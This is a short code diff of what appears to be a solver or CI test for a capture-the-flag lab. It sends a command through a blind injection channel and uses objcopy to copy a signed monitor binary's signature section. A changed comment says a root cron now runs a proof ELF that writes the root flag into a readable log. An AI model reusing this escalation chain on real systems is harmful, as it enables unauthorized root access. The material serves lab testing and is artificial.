@@ -228,8 +228,9 @@ def main():
     print("PASS HTTP preview triggered native SSH2 command execution as eric")
 
     # Ask the target to return the original signature section through the same
-    # blind command channel, then attach it to a harmless CI ELF. The proof
-    # binary reports only EUID and root-file readability, never Flag contents.
+    # blind command channel, then attach it to a CI-only proof ELF. The real
+    # root cron runs it; it writes the Root Flag into the existing group-readable
+    # status log, which the player retrieves through the same eric SSH2 channel.
     preview(admin, host,
         "objcopy --dump-section .text_sig=/tmp/era-player.sig "
         "/opt/AV/periodic-checks/monitor && "
